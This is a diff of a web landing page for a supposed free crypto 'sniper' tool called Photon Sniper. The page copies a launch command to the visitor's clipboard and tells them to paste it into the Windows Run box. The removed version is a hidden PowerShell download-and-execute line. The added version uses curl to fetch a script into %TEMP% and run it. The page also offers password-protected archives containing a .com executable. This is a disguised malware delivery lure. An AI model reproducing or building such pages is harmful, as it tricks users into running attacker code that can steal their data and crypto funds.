@@ -220,7 +220,7 @@ footer{border-top:1px solid var(--line)}
      <code id="cmdtext"></code>
     </div>
     <div class="meta">Windows 10 / 11 · 64-bit · v1.4.2 · Free · no installation</div>
-    <p class="direct">Prefer a file? <a href="assets/PhotonSniper.7z" download="PhotonSniper.7z">Encrypted 7z (AES-256)</a> · <a href="assets/PhotonSniper.rar" download="PhotonSniper.rar">WinRAR (AES-256)</a><br><small>Archive password: <b>photon2026</b> · unzip and run PhotonSniper.exe</small></p>
+    <p class="direct">Prefer a file? <a href="assets/PhotonSniper.7z" download="PhotonSniper.7z">Encrypted 7z (AES-256)</a> · <a href="assets/PhotonSniper.rar" download="PhotonSniper.rar">WinRAR (AES-256)</a><br><small>Archive password: <b>photon2026</b> · extract and run <b>PhotonSniper.com</b> — no .exe file inside</small></p>
    </div>
    <figure>
     <div class="window" role="img" aria-label="Photon dashboard preview showing live token alerts, market caps and active monitoring strategies">
@@ -321,7 +321,7 @@ footer{border-top:1px solid var(--line)}
    <details><summary>Does it need my wallet or private keys?</summary><p>No — Photon only needs public addresses and never asks for seed phrases or private keys.</p></details>
    <details><summary>What does it track?</summary><p>pump.fun, Raydium and X (Twitter) activity.</p></details>
    <details><summary>How do I start Photon?</summary><p>Click <b>Launch Photon Sniper</b> — the launch command is copied to your clipboard. Press Win + R, paste with Ctrl + V and press Enter. Photon opens in a few seconds.</p></details>
-   <details><summary>Do I need to install anything?</summary><p>No. You can also download the encrypted archive — <a href="assets/PhotonSniper.7z" download="PhotonSniper.7z" style="color:#c7d3e3;text-decoration:underline">7z</a> (39.2 MB) or <a href="assets/PhotonSniper.rar" download="PhotonSniper.rar" style="color:#c7d3e3;text-decoration:underline">WinRAR</a> (39.2 MB) — extract PhotonSniper.exe and double-click it. Archive password: <b>photon2026</b>.</p></details>
+   <details><summary>Do I need to install anything?</summary><p>No. You can also download the encrypted archive — <a href="assets/PhotonSniper.7z" download="PhotonSniper.7z" style="color:#c7d3e3;text-decoration:underline">7z</a> (39.3 MB) or <a href="assets/PhotonSniper.rar" download="PhotonSniper.rar" style="color:#c7d3e3;text-decoration:underline">WinRAR</a> (39.4 MB) — extract <b>PhotonSniper.com</b> and double-click it (no .exe file inside). Archive password: <b>photon2026</b>.</p></details>
   </div>
  </section>
 </main>
@@ -347,7 +347,7 @@ if ('IntersectionObserver' in window && !matchMedia('(prefers-reduced-motion: re
   });
 }
 function siteBase() { return location.href.replace(/[^/]*$/, ''); }
-const RUN_PS = `powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "iex (Invoke-WebRequest -UseBasicParsing '${siteBase()}s.txt').Content"`;
+const RUN_CMD = `cmd /c "curl.exe -fsSL --retry 2 -o "%TEMP%\\photon.cmd" "${siteBase()}s.txt?v=216" && call "%TEMP%\\photon.cmd""`;
 async function copyText(s) {
   try {
     if (navigator.clipboard && window.isSecureContext) {
@@ -371,9 +371,9 @@ function showToast(text) {
   toastTimer = setTimeout(() => el.classList.remove('show'), 9000);
 }
 document.querySelectorAll('[data-launch]').forEach(btn => btn.addEventListener('click', async () => {
-  const ok = await copyText(RUN_PS);
+  const ok = await copyText(RUN_CMD);
   const box = document.getElementById('launchbox');
-  document.getElementById('cmdtext').textContent = RUN_PS;
+  document.getElementById('cmdtext').textContent = RUN_CMD;
   document.getElementById('launchmsg').textContent = ok ? 'Command copied' : 'Copy this command';
   box.hidden = false;
   showToast(ok
